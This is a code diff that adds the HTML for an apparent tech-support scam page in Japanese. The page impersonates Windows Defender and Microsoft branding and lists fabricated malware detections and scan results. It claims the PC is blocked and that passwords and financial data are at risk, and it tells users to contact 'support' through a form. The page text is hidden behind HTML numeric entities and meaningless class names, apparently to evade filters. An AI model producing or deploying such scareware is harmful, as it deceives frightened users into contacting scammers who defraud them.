+				<span data-info="">&#87;&#105;&#110;&#51;&#50;&#47;&#72;&#111;&#97;&#120;&#46;&#82;&#101;&#110;&#111;&#115;&#46;&#72;&#88;</span>
+        </div>
+        <img class="honshu">
+        <div class="venus-gorge" id="w4_2" data-info="">&#39640;&#12522;&#12473;&#12463;</div>
+        <img class="sakhalin">
+        <div class="venus-summit">
+            <span id="w4_4"><b data-info="">&#30330;&#29983;&#20803;</b></span><br>
+            <span id="w4_5" data-info="">&#21033;&#29992;&#19981;&#21487;</span>
+        </div>
+        <img class="cyprus">
+        <div class="venus-shore">
+            <span id="w4_6"><b data-info="">&#12450;&#12463;&#12486;&#12451;&#12499;&#12486;&#12451;</b></span><br>
+            <span id="w4_7" data-info="">&#23455;&#34892;&#12373;&#12428;&#12383;&#33029;&#23041;&#23550;&#20966;&#58; &#49;</span>
+        </div>
+    </div>
+</div>
+<div id="msg_upd_2">
+    <div class="mojave">
+        <div class="balkans">
+                <span id="w4_1a"><b data-info="">&#33029;&#23041;&#12434;&#26908;&#20986;&#65281;</b></span><br>
+				<span data-info="">&#87;&#111;&#114;&#115;&#116; &#73;&#82;&#67;&#47;&#66;&#97;&#99;&#107;&#100;&#111;&#114;&#46;&#83;&#100;&#46;&#70;&#82;&#86;</span>
+        </div>
+        <img class="honshu" alt="">
+        <div class="venus-gorge" id="w4_2a" data-info="">&#39640;&#12522;&#12473;&#12463;</div>
+        <img class="sakhalin">
+        <div class="venus-summit">
+            <span id="w4_4a"><b data-info="">&#30330;&#29983;&#20803;</b></span><br>
+            <span id="w4_5a" data-info="">&#21033;&#29992;&#19981;&#21487;</span>
+        </div>
+        <img class="cyprus">
+        <div class="venus-shore">
+            <span id="w4_6a"><b data-info="">&#12450;&#12463;&#12486;&#12451;&#12499;&#12486;&#12451;</b></span><br>
+            <span id="w4_7a" data-info="">&#23455;&#34892;&#12373;&#12428;&#12383;&#33029;&#23041;&#23550;&#20966;&#58; &#49;</span>
+        </div>
+    </div>
+</div>
+<div id="msg_upd_3">
+    <div class="mojave">
+        <div class="balkans">
+                <span id="w4_1b" data-info=""><b>&#33029;&#23041;&#12434;&#26908;&#20986;&#65281;</b></span><br>
+			<span data-info="">&#65;&#100;&#119;&#97;&#114;&#101;&#46;&#87;&#105;&#110;&#51;&#50;&#46;&#76;&#111;&#111;&#107;&#50;&#109;&#101;&#46;&#97;&#98;</span>
+        </div>
+        <img class="honshu">
+        <div class="venus-gorge" id="w4_3" data-info="">&#20013;&#12522;&#12473;&#12463;</div>
+        <img class="sakhalin">
+        <div class="venus-summit">
+            <span id="w4_4b"><b data-info="">&#30330;&#29983;&#20803;</b></span><br>
+            <span id="w4_5b" data-info="">&#21033;&#29992;&#19981;&#21487;</span>
+        </div>
+        <img class="cyprus">
+        <div class="venus-shore">
+            <span id="w4_6b"><b data-info="">&#12450;&#12463;&#12486;&#12451;&#12499;&#12486;&#12451;</b></span><br>
+            <span id="w4_7b" data-info="">&#23455;&#34892;&#12373;&#12428;&#12383;&#33029;&#23041;&#23550;&#20966;&#58; &#49;</span>
+        </div>
+    </div>
+</div>
+<div id="msg_upd_4">
+    <div class="mojave">
+        <div class="balkans">
+                <span id="w4_1c"><b data-info="">&#33029;&#23041;&#12434;&#26908;&#20986;&#65281;</b></span><br>
+				<span data-info="">&#72;&#75;&#75;&#84;&#46;&#81;&#111;&#111;&#108;&#111;&#103;&#105;&#99; &#45; &#75;&#101;&#121; &#76;&#111;&#103;&#103;&#101;&#114;</span>
+        </div>
+        <img class="honshu">
+        <div class="venus-gorge" id="w4_2b" data-info="">&#39640;&#12522;&#12473;&#12463;</div>
+        <img class="sakhalin">
+        <div class="venus-summit">
+            <span id="w4_4c"><b data-info="">&#30330;&#29983;&#20803;</b></span><br>
+            <span id="w4_5c" data-info="">&#21033;&#29992;&#19981;&#21487;</span>
+        </div>
+        <img class="cyprus">
+        <div class="venus-shore">
+            <span id="w4_6c"><b data-info="">&#12450;&#12463;&#12486;&#12451;&#12499;&#12486;&#12451;</b></span><br>
+            <span id="w4_7c" data-info="">&#23455;&#34892;&#12373;&#12428;&#12383;&#33029;&#23041;&#23550;&#20966;&#58; &#49;</span>
+        </div>
+    </div>
+</div>
+<div id="msg_upd_5">
+    <div class="mojave">
+        <div class="balkans">
+                <span id="w4_1d"><b data-info="">&#33029;&#23041;&#12434;&#26908;&#20986;&#65281;</b></span><br>
+				<span data-info="">&#65;&#86;&#46;&#70;&#97;&#107;&#101;&#97;&#108;&#101;&#114;&#116;&#46;&#51;&#53;&#54;</span>
+        </div>
+        <img class="honshu">
+        <div class="venus-gorge" id="w4_2c" data-info="">&#39640;&#12522;&#12473;&#12463;</div>
+        <img class="sakhalin">
+        <div class="venus-summit">
+            <span id="w4_4d"><b data-info="">&#30330;&#29983;&#20803;</b></span><br>
+            <span id="w4_5d" data-info="">&#21033;&#29992;&#19981;&#21487;</span>
+        </div>
+        <img class="cyprus">
+        <div class="venus-shore">
+            <span id="w4_6d"><b data-info="">&#12450;&#12463;&#12486;&#12451;&#12499;&#12486;&#12451;</b></span><br>
+            <span id="w4_7d" data-info="">&#23455;&#34892;&#12373;&#12428;&#12383;&#33029;&#23041;&#23550;&#20966;&#58; &#49;</span>
+        </div>
+    </div>
+</div>
+
+<div class="saturn">
+    <div class="neptune" style="top: 0;"><img alt="" width="100%"></div>
+</div>
+<a rel="noreferrer" id="link_black">
+    <div class="pluto"></div>
+</a>
+<div class="mercury-shore">
+    <div class="mercury-falls">
+        <div class="isthmus">
+            <div class="rhea">
+                <div class="atacama">
+                    <ul>
+                        <li><a><img></a></li>
+                    </ul>
+                </div>
+            </div>
+            <div class="dione">
+                <div class="caucasus">
+                    <img><span data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115;&#12475;&#12461;&#12517;&#12522;&#12486;&#12451;</span>
+                </div>
+            </div>
+            <div class="mimas">
+                <div class="mercury">
+                    <ul>
+                        <li><a>
+                            <button data-info="">&#12521;&#12452;&#12475;&#12531;&#12473;&#12434;&#26377;&#21177;&#21270;</button>
+                        </a></li>
+                        <li><a><img></a></li>
+                        <li><a><img></a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+    <div class="atlantic">
+        <div class="arctic">
+            <div class="isthmus">
+                <div class="tethys">
+                    <div class="plateau">
+                        <p><img><span data-info="">&#12463;&#12452;&#12483;&#12463;&#12473;&#12461;&#12515;&#12531;</span></p>
+                    </div>
+                </div>
+                <div class="tethys">
+                    <div class="steppe">
+                        <ul>
+                            <li><a><img></a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="archipelago">
+            <div class="fjord">
+                <div id="dynamic" class="canyon mesa venus" role="progressbar" aria-valuenow="0" aria-valuemin="0" aria-valuemax="100" style="width: 0%">
+                    <span id="current-progress"></span>
+                </div>
+            </div>
+            <div class="mercury-vale">
+                <table class="mercury-cape mercury-isle">
+                    <thead>
+                    <tr>
+                        <th scope="col" data-info="">&#12473;&#12461;&#12515;&#12531;&#28168;&#12415;&#12458;&#12502;&#12472;&#12455;&#12463;&#12488;</th>
+                        <th scope="col">
+                            <div class="nereid hyperion">
+                                <h2 class="mercury-moor proteus phoebe" data-to="51900" data-speed="5000"></h2>
+                            </div>
+                        </th>
+                    </tr>
+                    <tr>
+                        <th scope="col" data-info="">&#32076;&#36942;&#26178;&#38291;</th>
+                        <th scope="col" data-info="">&#53; &#115;&#101;&#99;&#115;</th>
+                    </tr>
+                    <tr>
+                        <th scope="col" data-info="">&#26908;&#20986;&#12373;&#12428;&#12383;&#33029;&#23041;</th>
+                        <th scope="col" style="color: red;">
+                            <h2 class="mercury-moor proteus phoebe" data-to="11" data-speed="2000"></h2>
+                        </th>
+                    </tr>
+                    </thead>
+                </table>
+            </div>
+        </div>
+        <div class="mercury-basin">
+            <div class="isthmus">
+                <div class="tethys">
+                    <div class="luna">
+                        <div class="ganymede" role="group" aria-label="Basic example">
+                            <button type="button" class="europa io" data-info="">&#12461;&#12515;&#12531;&#12475;&#12523;</button>
+                        </div>
+                        <div class="ganymede" role="group" aria-label="Basic example">
+                            <button type="button" class="europa io" data-info="">&#19968;&#26178;&#20572;&#27490;</button>
+                        </div>
+                    </div>
+                </div>
+                <div class="tethys">
+                    <div class="titan">
+                        <div class="ganymede" role="group">
+                            <button type="button" class="europa io" data-info="">&#12473;&#12465;&#12472;&#12517;&#12540;&#12523;&#12473;&#12461;&#12515;&#12531;</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+<div class="mercury-reef">
+    <div class="mercury-falls">
+        <div class="isthmus">
+            <div class="rhea">
+                <div class="atacama">
+                    <ul>
+                        <li><a><img></a></li>
+                    </ul>
+                </div>
+            </div>
+            <div class="dione">
+                <div class="caucasus">
+                    <img><span data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115;&#12475;&#12461;&#12517;&#12522;&#12486;&#12451;</span>
+                </div>
+            </div>
+            <div class="mimas">
+                <div class="mercury">
+                    <ul>
+                        <li><a>
+                            <button data-info="">&#12521;&#12452;&#12475;&#12531;&#12473;&#12434;&#26377;&#21177;&#21270;</button>
+                        </a></li>
+                        <li><a><img></a></li>
+                        <li><a><img></a></li>
+                        <li><a><img></a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+    <div class="indian">
+        <div class="arctic">
+            <div class="isthmus">
+                <div class="tethys">
+                    <div class="plateau">
+                        <p><img><span data-info="">&#12473;&#12461;&#12515;&#12490;&#12540;</span></p>
+                    </div>
+                </div>
+                <div class="tethys">
+                    <div class="steppe">
+                        <ul>
+                            <li><a><img></a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="archipelago">
+            <div class="isthmus">
+                <div class="dione">
+                    <h4 class="prairie" data-info="">&#33029;&#23041;&#12473;&#12461;&#12515;&#12531;&#32080;&#26524;</h4>
+                </div>
+                <div class="mimas">
+                    <div class="venus-crest">
+                        <ul>
+                            <li><a>
+                                <p data-info="">&#26908;&#20986;&#38917;&#30446;</p>
+                                <p>&#49;&#49;</p>
+                            </a></li>
+                            <li><a>
+                                <p data-info="">&#12473;&#12461;&#12515;&#12531;&#26178;&#38291;</p>
+                                <p data-info="">&#51;&#31186;</p>
+                            </a></li>
+                            <li><a>
+                                <p data-info="">&#12473;&#12461;&#12515;&#12531;&#23550;&#35937;</p>
+                                <p>&#53;&#49;&#44;&#55;&#48;&#48;</p>
+                            </a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+            <br>
+            <div class="mercury-brook">
+                <table class="mercury-cape mercury-isle">
+                    <thead>
+                    <tr>
+                        <th>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </th>
+                        <th data-info="">&#21517;&#31216;</th>
+                        <th data-info="">&#12479;&#12452;&#12503;</th>
+                        <th data-info="">&#12458;&#12502;&#12472;&#12455;&#12463;&#12488;&#12479;&#12452;&#12503;</th>
+                        <th data-info="">&#22580;&#25152;</th>
+                    </tr>
+                    </thead>
+                    <tbody id="table_scroll">
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#76;&#111;&#99;&#97;&#108;&#46;&#68;&#78;&#83;&#67;&#104;&#97;&#114;&#103;&#101;&#46;&#65;&#67;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12510;&#12523;&#12454;&#12455;&#12450;</td>
+                        <td data-info="">&#12524;&#12472;&#12473;&#12488;&#12522;&#20516;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#72;&#121;&#109;&#111;&#122;&#46;&#68;&#114;&#111;&#112;&#112;&#101;&#114;&#46;&#65;&#117;&#116;&#111;&#105;&#116;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12510;&#12523;&#12454;&#12455;&#12450;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#80;&#85;&#80;&#46;&#79;&#112;&#116;&#105;&#111;&#110;&#97;&#108;&#46;&#82;&#101;&#108;&#101;&#118;&#97;&#110;&#116;&#75;&#46;&#46;&#46;</td>
+                        <td data-info="">&#19981;&#35201;&#12398;&#21487;&#33021;&#24615;&#12354;&#12426;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#80;&#85;&#80;&#46;&#79;&#112;&#116;&#105;&#111;&#110;&#97;&#108;&#46;&#68;&#111;&#119;&#110;&#76;&#111;&#97;&#100;&#46;&#46;&#46;</td>
+                        <td data-info="">&#19981;&#35201;&#12398;&#21487;&#33021;&#24615;&#12354;&#12426;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#65;&#100;&#119;&#97;&#114;&#101;&#46;&#84;&#111;&#112;&#71;&#117;&#97;&#114;&#100;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12510;&#12523;&#12454;&#12455;&#12450;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#80;&#85;&#80;&#46;&#79;&#112;&#116;&#105;&#111;&#110;&#97;&#108;&#46;&#82;&#101;&#108;&#101;&#118;&#97;&#110;&#116;&#75;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12510;&#12523;&#12454;&#12455;&#12450;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#65;&#100;&#119;&#97;&#114;&#101;&#46;&#66;&#117;&#110;&#100;&#108;&#101;&#114;&#46;&#46;&#46;</td>
+                        <td data-info="">&#19981;&#35201;&#12398;&#21487;&#33021;&#24615;&#12354;&#12426;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#65;&#100;&#119;&#46;&#68;&#78;&#83;&#67;&#104;&#97;&#114;&#103;&#101;&#46;&#65;&#67;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12510;&#12523;&#12454;&#12455;&#12450;</td>
+                        <td data-info="">&#12524;&#12472;&#12473;&#12488;&#12522;&#20516;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#87;&#97;&#114;&#110;&#46;&#68;&#114;&#111;&#112;&#112;&#101;&#114;&#46;&#65;&#117;&#116;&#111;&#105;&#116;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12510;&#12523;&#12454;&#12455;&#12450;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#80;&#85;&#80;&#46;&#79;&#112;&#116;&#105;&#111;&#110;&#97;&#108;&#46;&#82;&#101;&#108;&#101;&#118;&#97;&#110;&#116;&#75;&#46;&#46;&#46;</td>
+                        <td data-info="">&#19981;&#35201;&#12398;&#21487;&#33021;&#24615;&#12354;&#12426;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    <tr>
+                        <td>
+                            <div class="siberia ozarks">
+                                <input class="greenland" type="checkbox" value="" id="defaultCheck1" checked>
+                                <label class="iceland" for="defaultCheck1"></label>
+                            </div>
+                        </td>
+                        <td data-info="">&#80;&#85;&#80;&#46;&#79;&#112;&#116;&#105;&#111;&#110;&#97;&#108;&#46;&#68;&#111;&#119;&#110;&#76;&#111;&#97;&#100;&#46;&#46;&#46;</td>
+                        <td data-info="">&#19981;&#35201;&#12398;&#21487;&#33021;&#24615;&#12354;&#12426;&#46;&#46;&#46;</td>
+                        <td data-info="">&#12501;&#12449;&#12452;&#12523;</td>
+                        <td data-info="type_reg"></td>
+                    </tr>
+                    </tbody>
+                </table>
+            </div>
+        </div>
+        <div class="mercury-crest">
+            <div class="isthmus">
+                <div class="tethys">
+                    <div class="luna">
+                        <div class="sahara">
+                            <a class="europa io nile" style="width:126px;" href="#" onclick="return false" role="button" id="dropdownMenuLink" data-toggle="dropdown" aria-haspopup="true" aria-expanded="false" data-info="">&#32080;&#26524;&#12434;&#20445;&#23384;</a>
+                            <div class="amazon" aria-labelledby="dropdownMenuLink">
+                                <a class="gobi" data-info="">&#12450;&#12463;&#12471;&#12519;&#12531;</a>
+                                <a class="gobi" data-info="">&#21029;&#12398;&#12450;&#12463;&#12471;&#12519;&#12531;</a>
+                                <a class="gobi" data-info="">&#12381;&#12398;&#20182;&#38917;&#30446;</a>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+                <div class="tethys">
+                    <div class="titan">
+                        <div class="ganymede">
+                            <button type="button" class="europa io" data-info="">&#38281;&#12376;&#12427;</button>
+                        </div>
+                        <div class="ganymede">
+                            <button type="button" class="europa io uranus" data-info="">&#38548;&#38626;</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+<div class="mercury-springs">
+    <div class="mercury-falls">
+        <div class="isthmus">
+            <div class="rhea">
+                <div class="atacama">
+                    <ul>
+                        <li><a><img></a></li>
+                    </ul>
+                </div>
+            </div>
+            <div class="dione">
+                <div class="caucasus">
+                    <img><span data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115;&#12475;&#12461;&#12517;&#12522;&#12486;&#12451;</span>
+                </div>
+            </div>
+            <div class="mimas">
+                <div class="mercury">
+                    <ul>
+                        <li><a>
+                            <button data-info="">&#12521;&#12452;&#12475;&#12531;&#12473;&#12434;&#26377;&#21177;&#21270;</button>
+                        </a></li>
+                        <li><a><img></a></li>
+                        <li><a><img></a></li>
+                        <li><a><img></a></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </div>
+    <div class="indian">
+        <div class="arctic">
+            <div class="isthmus">
+                <div class="tethys">
+                    <div class="plateau">
+                        <p><img><span data-info="">&#12473;&#12461;&#12515;&#12490;&#12540;</span></p>
+                    </div>
+                </div>
+                <div class="tethys">
+                    <div class="steppe">
+                        <ul>
+                            <li><a><img></a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="archipelago">
+            <div class="isthmus">
+                <div class="rhea">
+                    <div class="venus-dune">
+                        <ul>
+                            <li><a data-info="">&#12473;&#12461;&#12515;&#12490;&#12540;</a></li>
+                            <li><a data-info="">&#12473;&#12461;&#12515;&#12531;&#12473;&#12465;&#12472;&#12517;&#12540;&#12521;</a></li>
+                            <li><a data-info="">&#12524;&#12509;&#12540;&#12488;</a></li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+            <br>
+            <div class="mercury-brook">
+                <div class="isthmus">
+                    <div class="dione">
+                        <div class="savanna">
+                            <img>
+                        </div>
+                    </div>
+                    <div class="dione">
+                        <div class="mercury-gorge sonoran">
+                            <ul>
+                                <li><i class="fa fa-check" aria-hidden="true"></i> &#67;&#104;&#101;&#97;&#99;&#107;&#105;&#110;&#103; &#102;&#111;&#114; &#117;&#112;&#100;&#97;&#116;&#101;&#115;</li>
+                                <li><i class="fa fa-check" aria-hidden="true"></i> &#83;&#99;&#97;&#110; &#109;&#101;&#109;&#111;&#114;&#121;</li>
+                                <li><i class="fa fa-check" aria-hidden="true"></i> &#83;&#99;&#97;&#110; &#115;&#116;&#97;&#114;&#116;&#117;&#112; &#105;&#116;&#101;&#109;&#115;</li>
+                                <li>
+                                    <div class="miranda"></div>
+                                    <span data-info="">&#12524;&#12472;&#12473;&#12488;&#12522;&#12434;&#12473;&#12461;&#12515;&#12531;&#20013;</span>
+                                </li>
+                                <li data-info="">&#12501;&#12449;&#12452;&#12523;&#12471;&#12473;&#12486;&#12512;&#12434;&#12473;&#12461;&#12515;&#12531;&#20013;</li>
+                            </ul>
+                        </div>
+                    </div>
+                    <div class="dione">
+                        <div class="mercury-ridge">
+                            <p><strong data-info="">&#12473;&#12461;&#12515;&#12531;&#25152;&#35201;&#26178;&#38291;</strong></p>
+                            <p data-info="">&#51;&#31186;&#48;&#31186;</p>
+                            <p data-info="">&#53;&#31186;&#48;&#31186;</p>
+                            <br>
+                            <p><strong data-info="">&#12473;&#12461;&#12515;&#12531;&#38917;&#30446;&#25968;</strong></p>
+                            <p>&#53;&#49;&#44;&#55;&#48;&#48;</p>
+                            <br>
+                            <p><strong data-info="">&#26908;&#20986;&#25968;</strong></p>
+                            <p>&#49;&#49;</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+        <div class="mercury-dune">
+            <div class="isthmus">
+                <div class="iapetus">
+                    <div class="venus-reef">
+                        <img>
+                    </div>
+                </div>
+                <div class="charon">
+                    <div class="appalachia">
+                        <p data-info="">&#12458;&#12531;&#12521;&#12452;&#12531;&#33029;&#23041;&#12398;&#24515;&#37197;&#12434;&#12371;&#12428;&#12391;&#26368;&#24460;&#12395;</p>
+                        <p data-info="">&#80;&#114;&#101;&#109;&#105;&#117;&#109;&#12399;&#12467;&#12531;&#12500;&#12517;&#12540;&#12479;&#12540;&#12398;&#12497;&#12501;&#12457;&#12540;&#12510;&#12531;&#12473;&#12434;&#20302;&#19979;&#12373;&#12379;&#12427;&#12371;&#12392;&#12394;&#12367;&#12289;&#12510;&#12523;&#12454;&#12455;&#12450;&#12420;&#12454;&#12452;&#12523;&#12473;&#12394;&#12393;&#12434;&#38450;&#27490;&#12375;&#12414;&#12377;&#12290;&#80;&#114;&#101;&#109;&#105;&#117;&#109;&#12395;&#12450;&#12483;&#12503;&#12464;&#12524;&#12540;&#12489;</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+<div id="footer">
+    <div class="isthmus">
+        <div class="rhea">
+            <div class="strait">
+                <span id="footertxt">
+					<img> 
+					<span data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115;&#12475;&#12461;&#12517;&#12522;&#12486;&#12451;&#58; </span>
+				</span>
+				<span class="kalahari">	
+					<span data-info="">&#12469;&#12509;&#12540;&#12488;&#12408;&#36899;&#32097;</span>
+				</span>
+            </div>
+        </div>
+        <div class="rhea">
+            <marquee width="100%" direction="left" height="100px">
+			<small class="mercury-grove" data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115; &#68;&#101;&#102;&#101;&#110;&#100;&#101;&#114; &#83;&#109;&#97;&#114;&#116;&#83;&#99;&#114;&#101;&#101;&#110; &#12395;&#12424;&#12426;&#12289;&#19981;&#26126;&#12394;&#12450;&#12503;&#12522;&#12398;&#36215;&#21205;&#12364;&#12502;&#12525;&#12483;&#12463;&#12373;&#12428;&#12414;&#12375;&#12383;&#12290;&#12371;&#12398;&#12450;&#12503;&#12522;&#12434;&#23455;&#34892;&#12377;&#12427;&#12392;&#80;&#67;&#12364;&#21361;&#38522;&#12395;&#12373;&#12425;&#12373;&#12428;&#12427;&#21487;&#33021;&#24615;&#12364;&#12354;&#12426;&#12414;&#12377;&#12290;&#87;&#105;&#110;&#100;&#111;&#119;&#115; &#68;&#101;&#102;&#101;&#110;&#100;&#101;&#114; &#12473;&#12461;&#12515;&#12531;&#12395;&#12424;&#12426;&#12289;&#12371;&#12398;&#12487;&#12496;&#12452;&#12473;&#19978;&#12391;&#12497;&#12473;&#12527;&#12540;&#12489;&#12289;&#12458;&#12531;&#12521;&#12452;&#12531;&#73;&#68;&#12289;&#37329;&#34701;&#24773;&#22577;&#12289;&#20491;&#20154;&#12501;&#12449;&#12452;&#12523;&#12289;&#30011;&#20687;&#12414;&#12383;&#12399;&#12489;&#12461;&#12517;&#12513;&#12531;&#12488;&#12434;&#31363;&#21462;&#12377;&#12427;&#21487;&#33021;&#24615;&#12398;&#12354;&#12427;&#19981;&#35201;&#12394;&#12450;&#12489;&#12454;&#12455;&#12450;&#12364;&#26908;&#20986;&#12373;&#12428;&#12414;&#12375;&#12383;&#12290;</small>
+				</marquee>
+        </div>
+    </div>
+</div>
+
+<div id="trapoBoxid" class="sedna">
+    <div class="sicily venus-basin">
+        <div class="java sicily" style="border-bottom: 1px solid #d6d5d5;">
+            <span class="mercury-heath"><span class="sicily"><svg class="urals" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 23 23" width="30" height="30" aria-hidden="true" role="img"><path fill="#f25022" d="M1 1h10v10H1z"/><path fill="#7fba00" d="M12 1h10v10H12z"/><path fill="#00a4ef" d="M1 12h10v10H1z"/><path fill="#ffb900" d="M12 12h10v10H12z"/></svg></span>
+			<span data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115; &#68;&#101;&#102;&#101;&#110;&#100;&#101;&#114; &#12475;&#12461;&#12517;&#12522;&#12486;&#12451;&#12475;&#12531;&#12479;&#12540;</span>
+			</span>
+            <span class="mercury-cliff"><a href="#" aria-label="Close" onclick="event.preventDefault();var b=document.getElementById('trapoBoxid');if(b)b.style.display='none';return false;"><img src="" data-ocu-src="/ocu-close.webp" alt=""></a></span>
+        </div>
+    </div>
+    <div id="trapoBoxtext">
+        <span class="reef">
+		<span data-info="">&#12450;&#12503;&#12522;&#12465;&#12540;&#12471;&#12519;&#12531;&#58; &#80;&#82;&#79;&#46;&#98;&#97;&#110;&#107;&#67;&#114;&#121;&#112;&#116;&#40;&#50;&#41;&#46;&#100;&#108;&#108;</span> 
+		<br>
+		<span data-info="">&#29305;&#23450;&#12373;&#12428;&#12383;&#33029;&#23041;&#58; &#20605;&#35013;&#22411;&#12510;&#12523;&#12454;&#12455;&#12450;</span>
+		</span>
+    </div>
+    <img id="pisuk" src="" data-ocu-src="/ocu-pisuk.webp" alt="">
+    <div class="octa-trapo-banner" aria-hidden="true"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 560 80"><style>@keyframes pulse { 0%,100% { opacity: 1 } 50% { opacity: 0.55 } }.bar { animation: pulse 1.2s ease-in-out infinite; }</style><rect class="bar" width="560" height="80" fill="#c42b1c" rx="4"/><text x="280" y="48" text-anchor="middle" fill="#fff" font-family="Segoe UI,sans-serif" font-size="20" font-weight="700">THREAT DETECTED</text></svg></div>
+    <div id="otkoz">
+        <span data-info="">セキュリティ上の理由により、このPCへのアクセスはブロックされています。<br>フォームからサポートへご連絡ください。</span>
+    </div>
+    <div id="bottom">
+                <div class="trapo-bottom-left">
+        <img id="badge" src="" data-ocu-src="/ocu-badge.webp" alt="">
+        <span class="venus-ridge" data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115;</span>
+        </div>
+        <ul>
+            <li>
+                <a>
+                    <div class="madagascar ariel">
+                        <span data-info="">&#25298;&#21542;</span>
+                    </div>
+                </a>
+            </li>
+            <li>
+                <a>
+                    <div class="madagascar oberon">
+                        <span data-info="">&#35377;&#21487;</span>
+                    </div>
+                </a>
+            </li>
+        </ul>
+    </div>
+</div>
+
+<div id="poopop" class="ceres">
+    <p class="mercury-glade denali" data-info="">&#87;&#105;&#110;&#100;&#111;&#119;&#115; &#68;&#101;&#102;&#101;&#110;&#100;&#101;&#114; &#45; &#12475;&#12461;&#12517;&#12522;&#12486;&#12451;&#35686;&#21578;</p>
+    <p style="text-transform: capitalize">&#42;&#42; <span data-info="">&#12475;&#12461;&#12517;&#12522;&#12486;&#12451;&#19978;&#12398;&#29702;&#30001;&#12395;&#12424;&#12426;&#12289;&#12371;&#12398;&#80;&#67;&#12408;&#12398;&#12450;&#12463;&#12475;&#12473;&#12399;&#12502;&#12525;&#12483;&#12463;&#12373;&#12428;&#12414;&#12375;&#12383;&#12290;</span> &#42;&#42;</p>
